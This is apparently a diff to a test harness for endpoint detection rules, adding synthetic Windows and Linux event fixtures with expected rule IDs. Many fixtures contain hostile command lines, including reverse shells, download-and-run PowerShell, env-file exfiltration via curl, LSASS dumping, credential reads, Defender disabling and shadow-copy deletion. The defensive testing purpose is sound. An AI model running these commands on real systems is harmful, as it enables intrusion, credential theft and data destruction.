+        ("RDP client log cleared with wevtutil", proc(r"C:\Windows\System32\wevtutil.exe", "wevtutil cl Microsoft-Windows-TerminalServices-RDPClient/Operational", ofn="wevtutil.exe"), "203165", 13),
+        ("XOR-decoded command run", proc(PS, 'powershell -c "%s"' % XOR_CMD, ofn="PowerShell.EXE"), "203166", 13),
+        ("RDP history deleted", proc(CMD, r"cmd /c del /a:h C:\Users\alice\Documents\Default.rdp", ofn="Cmd.Exe"), "203167", 12),
+        ("m_enable patched in memory", proc(PS, 'powershell -c "[Reflection.Assembly]::Load($b); Add-Type -TypeDefinition $src; $f.m_enable = 0"', ofn="PowerShell.EXE"), "203168", 14),
+        ("script clears the RDP client log", scriptblock("wevtutil cl Microsoft-Windows-TerminalServices-RDPClient/Operational"), "203170", 13),
+        ("script decodes and runs XOR", scriptblock(XOR_CMD), "203171", 13),
+        ("script deletes RDP history", scriptblock(r"Remove-Item -Path 'HKCU:\Software\Microsoft\Terminal Server Client\Default' -Recurse"), "203172", 12),
+        ("script writes ToolShell web shell", scriptblock(r'$p = "C:\PROGRA~1\COMMON~1\MICROS~1\WEBSER~1\16\TEMPLATE\LAYOUTS\spinstall0.aspx"; Set-Content $p $x'), "203173", 14),
+        ("PowerUpSQL", scriptblock("Import-Module PowerUpSQL.ps1; Get-SQLInstanceDomain | Get-SQLServerInfo"), "203174", 13),
+        ("text rebuilt by index", scriptblock('$x = ("abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789-_abcdef")[1,2,3] -join \'\''), "203175", 13),
+        ("script patches m_enable", scriptblock("[Reflection.Assembly]::Load($b)\nAdd-Type -TypeDefinition $src\n$f.m_enable = 0"), "203176", 14),
+        ("PowerShell reverse shell", scriptblock(REVSHELL), "203177", 14),
+        ("script points a TypeLib at an internet script", scriptblock(r'Set-ItemProperty -Path "HKCU:\Software\Classes\TypeLib\{EAB22AC0-30C1-11CF-A7EB-0000C05BAE0B}\1.1\0\win32" -Name "(Default)" -Value "script:https://198.51.100.7/a.sct"'), "203178", 14),
+        ("script uses Doppelganger", scriptblock(r"& C:\Tools\Doppelganger.exe -o C:\Users\Public\l.bin"), "203179", 14),
+        ("near miss: an ordinary script block", scriptblock("Get-Process | Sort-Object CPU"), "not 2031", None),
+    ]
+
+
+def endpoint_approximations():
+    rmm = r"C:\Program Files (x86)\ScreenConnect Client (1a2b3c)\ScreenConnect.ClientService.exe"
+    return [
+        ("PDFast upd.exe for every user", regset(REG, r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\PDFast", r"C:\Users\alice\AppData\Local\PDFast\upd.exe"), "203180", 14),
+        ("code signed with a campaign certificate loaded", imageload(r"C:\Users\alice\Downloads\setup.exe", r"C:\Users\alice\Downloads\helper.dll", signature="KHOKHER ENTERPRISES LLC"), "203181", 14),
+        ("PuTTY starts rundll32", proc(RUNDLL, r"rundll32.exe C:\Users\alice\AppData\Local\Temp\p.dll,Start", parent=r"C:\Users\alice\Downloads\putty.exe", ofn="RUNDLL32.EXE"), "203182", 13),
+        ("browser extension starts Python in ProgramData", proc(r"C:\ProgramData\py\python.exe", r"C:\ProgramData\py\python.exe C:\ProgramData\py\x.py", parent=CMD, parent_cmd=EXT_CMD), "203183", 13),
+        ("browser extension starts encoded PowerShell", proc(PS, "powershell.exe -EncodedCommand SQBFAFgA", parent=CMD, parent_cmd=EXT_CMD, ofn="PowerShell.EXE"), "203184", 13),
+        ("browser extension starts pwsh -e", proc(r"C:\Program Files\PowerShell\7\pwsh.exe", "pwsh.exe -e SQBFAFgA", parent=CMD, parent_cmd=EXT_CMD, ofn="pwsh.dll"), "203185", 13),
+        ("Calendaromatic lookup", dnsq(r"C:\Users\alice\AppData\Local\Calendaromatic\cal.exe", "api.calendaromatic.com"), "203186", 13),
+        ("user-folder program opens dllhost", access(r"C:\Users\alice\AppData\Roaming\x\a.exe", r"C:\Windows\System32\dllhost.exe", "0x1fffff"), "203187", 12),
+        ("PuTTY creates a scheduled task", proc(r"C:\Windows\System32\schtasks.exe", r"schtasks /create /tn upd /tr C:\Users\Public\p.exe /sc onlogon", parent=r"C:\Users\alice\Downloads\putty.exe", ofn="schtasks.exe"), "203188", 13),
+        ("renamed AutoIt in Downloads", proc(r"C:\Users\alice\Downloads\note.exe", r"C:\Users\alice\Downloads\note.exe", description="AutoIt v3 Script"), "203189", 12),
+        ("discovery from a shell: analyst check", proc(r"C:\Windows\System32\systeminfo.exe", "systeminfo", parent=CMD, ofn="sysinfo.exe"), "203190", 8),
+        ("user-folder program sets a Run key: analyst check", regset(r"C:\Users\alice\AppData\Local\Temp\x.exe", RUN_KEY + r"\x", r"C:\Users\alice\AppData\Local\Temp\x.exe"), "203191", 8),
+        ("account added from a shell: analyst check", proc(r"C:\Windows\System32\net.exe", "net user backup P@ssw0rd1 /add", parent=CMD, ofn="net.exe"), "203192", 8),
+        ("WER starts cmd", proc(CMD, "cmd.exe /c whoami", parent=r"C:\Windows\System32\wermgr.exe", parent_cmd=r"C:\Windows\system32\wermgr.exe -k", ofn="Cmd.Exe"), "203200", 13),
+        ("PowerShell loads Veeam's library", imageload(PS, r"C:\Program Files\Veeam\Backup and Replication\Backup\Veeam.Backup.Common.dll", signature="Veeam Software Group GmbH"), "203201", 14),
+        ("argument-less rundll32 starts a program", proc(CMD, "cmd.exe /c whoami", parent=RUNDLL, parent_cmd=r"C:\Windows\system32\rundll32.exe", ofn="Cmd.Exe"), "203202", 13),
+        ("rundll32 started with no arguments", proc(RUNDLL, r"C:\Windows\system32\rundll32.exe", parent=r"C:\Users\Public\loader.exe", ofn="RUNDLL32.EXE"), "203203", 13),
+        ("service adds a user to administrators", proc(r"C:\Windows\System32\sc.exe", 'sc.exe create upd binPath= "cmd /c net localgroup administrators alice /add"', ofn="sc.exe"), "203204", 13),
+        ("program run with only a font file", proc(r"C:\Users\alice\Downloads\viewer.exe", r"C:\Users\alice\Downloads\viewer.exe C:\Users\alice\Downloads\arial.ttf"), "203205", 12),
+        ("wscript //e:vbscript on a text file", proc(r"C:\Windows\System32\wscript.exe", r"wscript.exe //e:vbscript C:\Users\Public\notes.txt", ofn="wscript.exe"), "203206", 13),
+        ("rundll32 runs VBScript", proc(RUNDLL, 'rundll32.exe vbscript:"\\..\\mshtml,RunHTMLApplication "+String(CreateObject("WScript.Shell").Run("calc"),0)', ofn="RUNDLL32.EXE"), "203207", 14),
+        ("Veeam credentials read with sqlcmd", proc(r"C:\Program Files\Microsoft SQL Server\Client SDK\ODBC\170\Tools\Binn\SQLCMD.EXE", r'sqlcmd -S localhost\VEEAMSQL2016 -Q "SELECT user_name,password FROM [VeeamBackup].[dbo].[Credentials]"', ofn="sqlcmd.exe"), "203208", 14),
+        ("script reads Veeam credentials", scriptblock("Invoke-Sqlcmd -Query 'SELECT * FROM [VeeamBackup].[dbo].[Credentials]'"), "203209", 14),
+        ("fake Vulkan Loader", proc(r"C:\Users\Public\vulkan-1.exe", r"C:\Users\Public\vulkan-1.exe", description="Vulkan Loader"), "203210", 13),
+        ("vulkaninfo under another name", proc(r"C:\Users\Public\svc.exe", r"C:\Users\Public\svc.exe", description="vulkaninfo"), "203211", 13),
+        ("wbadmin backs up NTDS", proc(r"C:\Windows\System32\wbadmin.exe", r"wbadmin start backup -backuptarget:\\10.0.0.5\share -include:C:\Windows\NTDS\ntds.dit -quiet", ofn="WBADMIN.EXE"), "203212", 13),
+        ("MSBuild starts pythonw from Public", proc(r"C:\Users\Public\py\pythonw.exe", r"C:\Users\Public\py\pythonw.exe x.py", parent=r"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe", ofn="pythonw.exe"), "203213", 13),
+        ("MSBuild starts a renamed Python", proc(r"C:\Users\Public\svc\host.exe", r"C:\Users\Public\svc\host.exe x.py", parent=r"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe", description="Python"), "203214", 13),
+        ("Defender menu entry removed with reg", proc(REG, r"reg delete HKCR\*\shellex\ContextMenuHandlers\EPP /f", parent=CMD, ofn="reg.exe"), "203215", 13),
+        ("script removes the Defender menu entry", scriptblock(r"Remove-Item -Path 'Registry::HKCR\*\shellex\ContextMenuHandlers\EPP' -Force"), "203216", 13),
+        ("Defender off through SystemSettingsAdminFlows", proc(r"C:\Windows\System32\SystemSettingsAdminFlows.exe", "SystemSettingsAdminFlows.exe Defender RTP 1", ofn="SystemSettingsAdminFlows.EXE"), "203217", 13),
+        ("Set-MpPreference turns off real-time monitoring", proc(PS, "powershell Set-MpPreference -DisableRealtimeMonitoring $true", parent=CMD, ofn="PowerShell.EXE"), "203218", 13),
+        ("script turns off real-time monitoring", scriptblock("Set-MpPreference -DisableRealtimeMonitoring $true"), "203219", 13),
+        ("Defender uninstalled", proc(PS, "powershell -c Uninstall-WindowsFeature -Name Windows-Defender", ofn="PowerShell.EXE"), "203220", 13),
+        ("script uninstalls Defender", scriptblock("Uninstall-WindowsFeature -Name Windows-Defender -Restart"), "203221", 13),
+        ("Defender event tracing off", regset(REG, r"HKLM\SYSTEM\CurrentControlSet\Control\WMI\Autologger\DefenderApiLogger\Start", "DWORD (0x00000000)"), "203222", 13),
+        ("fake WerFault starts cmd", proc(CMD, "cmd.exe /c whoami", parent=r"C:\Users\Public\WerFault.exe", ofn="Cmd.Exe"), "203223", 13),
+        ("wermgr outside Windows", proc(r"C:\Users\Public\wermgr.exe", r"C:\Users\Public\wermgr.exe"), "203224", 13),
+        ("PrinterBug coercion", proc(PYTHON, "python.exe printerbug.py contoso/alice@10.0.0.5 10.0.0.66", ofn="python.exe"), "203225", 13),
+        ("Windows Recall allowed", regset(REG, r"HKLM\Software\Policies\Microsoft\Windows\WindowsAI\DisableAIDataAnalysis", "DWORD (0x00000000)"), "203226", 12),
+        ("VMware VMCI disabled", proc(r"C:\Tools\devcon.exe", r'devcon.exe disable "PCI\VEN_15AD&DEV_0740"'), "203227", 13),
+        ("WinRAR writes a stream outside the folder", stream(r"C:\Program Files\WinRAR\WinRAR.exe", r"C:\Users\alice\Downloads\doc.pdf:..\..\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\x.lnk"), "203228", 14),
+        ("AnyDesk deletes shadow copies", proc(CMD, "cmd /c vssadmin delete shadows /all /quiet", parent=r"C:\Program Files (x86)\AnyDesk\AnyDesk.exe", ofn="Cmd.Exe"), "203229", 14),
+        ("shell started by a backup-deleting command", proc(r"C:\Windows\System32\conhost.exe", r"\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1", parent=CMD, parent_cmd="cmd /c bcdedit /set {default} recoveryenabled No", ofn="CONHOST.EXE"), "203230", 13),
+        ("shell uses rundll32 shell32 ShellExec_RunDLL", proc(RUNDLL, r"rundll32.exe shell32.dll,ShellExec_RunDLL C:\Users\Public\a.exe", parent=PS, ofn="RUNDLL32.EXE"), "203231", 12),
+        ("Explorer command padded with spaces", proc(CMD, "cmd.exe /c" + " " * 40 + "powershell -w h iwr http://198.51.100.7/a | iex", ofn="Cmd.Exe"), "203232", 13),
+        ("Equation Editor starts cmd", proc(CMD, "cmd.exe /c calc", parent=r"C:\Program Files\Common Files\microsoft shared\EQUATION\EQNEDT32.EXE", ofn="Cmd.Exe"), "203233", 14),
+        ("SharePoint web server runs whoami", proc(r"C:\Windows\System32\whoami.exe", "whoami", parent=r"C:\Windows\System32\inetsrv\w3wp.exe", parent_cmd=r'c:\windows\system32\inetsrv\w3wp.exe -ap "SharePoint - 80" -v "v4.0"', ofn="whoami.exe"), "203234", 14),
+        ("shell uses rundll32 zipfldr RouteTheCall", proc(RUNDLL, r"rundll32.exe zipfldr.dll,RouteTheCall C:\Users\Public\a.exe", parent=CMD, ofn="RUNDLL32.EXE"), "203235", 13),
+        ("Run value for a headless browser", proc(REG, r'reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v Edge /d "msedge.exe --headless --remote-debugging-port=9222" /f', parent=CMD, ofn="reg.exe"), "203236", 13),
+        ("PDFEditorUpdater Run value", regset(r"C:\Users\alice\AppData\Local\PDF Editor\PDFEditor.exe", RUN_KEY + r"\PDFEditorUpdater", r"C:\Users\alice\AppData\Local\PDF Editor\PDFEditor.exe"), "203237", 14),
+        ("PDF Editor Run value with --cm=", regset(r"C:\Users\alice\AppData\Local\PDF Editor\PDFEditor.exe", RUN_KEY + r"\PDFEditor", r'"C:\Users\alice\AppData\Local\PDF Editor\PDFEditor.exe" --cm=--fullupdate'), "203238", 14),
+        ("remote access tool installed for a Proton mailbox", proc(r"C:\Users\alice\Downloads\rmm-setup.exe", "rmm-setup.exe --mode Unattended --email ops@proton.me"), "203239", 13),
+        ("WebDAV DavSetCookie from a public IP", proc(RUNDLL, r"rundll32.exe C:\Windows\system32\davclnt.dll,DavSetCookie 45.61.1.10@80 http://45.61.1.10/a.wav", parent=SVCHOST, ofn="RUNDLL32.EXE"), "203240", 13),
+        ("shell rundll32 on a non-DLL file", proc(RUNDLL, "rundll32.exe payload.png,Start", parent=CMD, ofn="RUNDLL32.EXE"), "203241", 12),
+        ("fake RVTools starts csc", proc(r"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe", "csc.exe /noconfig x.cs", parent=r"C:\Users\alice\Downloads\RVTools.exe", ofn="csc.exe"), "203242", 13),
+        ("AppData program starts dllhost", proc(r"C:\Windows\System32\dllhost.exe", r"C:\Windows\System32\dllhost.exe", parent=r"C:\Users\alice\AppData\Roaming\x\a.exe", ofn="dllhost.exe"), "203243", 13),
+        ("task created to dump LSASS to a file", proc(r"C:\Windows\System32\schtasks.exe", r'schtasks /create /tn x /tr "cmd /c procdump -ma lsass.exe C:\Users\Public\l.dmp > C:\Users\Public\o.txt" /sc once /st 00:00', parent=CMD, ofn="schtasks.exe"), "203244", 14),
+        ("shadow copy of C: created", proc(r"C:\Windows\System32\vssadmin.exe", "vssadmin create shadow /for=C:", parent=CMD, ofn="VSSADMIN.EXE"), "203245", 13),
+        ("SyncAppvPublishingServer runs PowerShell", proc(r"C:\Windows\System32\wscript.exe", 'wscript.exe C:\\Windows\\System32\\SyncAppvPublishingServer.vbs "n;(iwr http://198.51.100.7/a)|iex"', ofn="wscript.exe"), "203246", 13),
+        ("SYSTEM task clears event logs", proc(r"C:\Windows\System32\schtasks.exe", 'schtasks /create /tn c /ru SYSTEM /tr "wevtutil cl Security" /sc once /st 00:00', parent=CMD, ofn="schtasks.exe"), "203247", 13),
+        ("Node.js runs a GUID-named script from AppData", proc(NODE, r"node.exe C:\Users\alice\AppData\Roaming\1a2b3c4d-1a2b-3c4d-5e6f-1a2b3c4d5e6f.js", ofn="node.exe"), "203248", 13),
+        ("Kaspersky program run with -dcsvc", proc(r"C:\Users\Public\avp.exe", "avp.exe -dcsvc", company="AO Kaspersky Lab"), "203249", 13),
+        ("-BXor in a command", proc(PS, 'powershell -c "$x = $a -BXor 0x22"', ofn="PowerShell.EXE"), "203250", 13),
+        ("script calls GetMethods()[306]", scriptblock("$m = [Ref].Assembly.GetType('System.Management.Automation.Utils').GetMethods()[306]"), "203251", 13),
+        ("Defender DLL written to Public", filecreate(r"C:\Users\Public\x.exe", r"C:\Users\Public\MpClient.dll"), "203252", 13),
+        ("ScreenConnect starts a program from Public", proc(r"C:\Users\Public\a.exe", r"C:\Users\Public\a.exe", parent=rmm), "203253", 12),
+        ("task runs a user-folder program with a data file", proc(r"C:\Users\Public\loader.exe", r"C:\Users\Public\loader.exe C:\Users\Public\data.bin", parent=SVCHOST, parent_cmd=SCHEDULE), "203254", 13),
+        ("YDArk driver loaded", driverload(r"C:\Windows\System32\drivers\ydark.sys"), "203255", 14),
+    ]
+
+
+def endpoint_linux():
+    py = "import base64;exec(base64.b64decode('%sQUJD%s'))" % LITELLM
+    return [
+        ("Linux: LiteLLM payload run by Python", execve("python3", "-c", py), "203300", 14),
+        ("Linux: curl posts to the trivy-action look-alike", execve("curl", "-X", "POST", "-d", "@/tmp/env.txt", "https://scan.aquasecurtiy.org/upload"), "203301", 14),
+        ("Linux: Shai-Hulud runner registration", execve("./config.sh", "--url", "https://github.com/acme/repo", "--unattended", "--name", "SHA1HULUD"), "203302", 14),
+        ("Linux: Shai-Hulud git branch", execve("git", "checkout", "-b", "shai-hulud"), "203303", 14),
+        ("near miss: an ordinary git branch", execve("git", "checkout", "-b", "feature"), "not 2033", None),
+        ("Linux: Shai-Hulud loader run by node", execve("node", "setup_bun.js"), "203304", 14),
+        ("Linux: Ruby reverse shell", execve("ruby", "-rsocket", "-e", 'f=TCPSocket.open("10.0.0.1",4444).to_i;exec("/bin/sh -i <&3 >&3 2>&3")'), "203305", 13),
+        ("Linux: program run from /run/*.pid", syscall_exec("/run/sshd.pid", "sshd.pid"), "203306", 14),
+        ("Linux: tee into three PHP files", execve("tee", "/var/www/html/a.php", "/var/www/html/b.php", "/var/www/html/c.php"), "203307", 13),
+        ("Linux: remote access tool for a Proton mailbox", execve("./rmm-installer", "--mode", "Unattended", "--email", "ops@proton.me"), "203308", 13),
+    ]
+
+
 def phases():
     aws_main, aws_burst, aws_sweep, aws_dryrun = aws()
     gh_main, gh_clones = github()
@@ -699,6 +1091,11 @@ def phases():
         ("entra", entra()),
         ("claude_desktop", claude()),
         ("sysmon_eid29", sysmon_eid29()),
+        ("endpoint_process", endpoint_process()),
+        ("endpoint_sysmon_more", endpoint_sysmon_more()),
+        ("endpoint_windows_logs", endpoint_windows_logs()),
+        ("endpoint_approximations", endpoint_approximations()),
+        ("endpoint_linux", endpoint_linux()),
     ]
 
 
@@ -733,7 +1130,8 @@ RULE_FILES = ["Windows_Sysmon/202000-sysmon_lsass_dump_injection.xml", "Active D
               "AWS/202200-amazon_aws_cloudtrail_guardduty.xml", "GitHub/202300-github_audit.xml",
               "GCP/202400-gcp_audit_scc.xml", "Office 365/202500-office365_bec.xml",
               "Microsoft Entra ID/202600-entra_id_risk.xml", "Claude Desktop/202700-claude_desktop.xml",
-              "Windows_Sysmon/128101-MITRE_TECHNIQUES_FROM_SYSMON_EVENT29.xml"]
+              "Windows_Sysmon/128101-MITRE_TECHNIQUES_FROM_SYSMON_EVENT29.xml",
+              "Endpoint Threats/203000-endpoint_threats_windows.xml", "Endpoint Threats/203300-endpoint_threats_linux.xml"]
 
 
 def rule_ids():
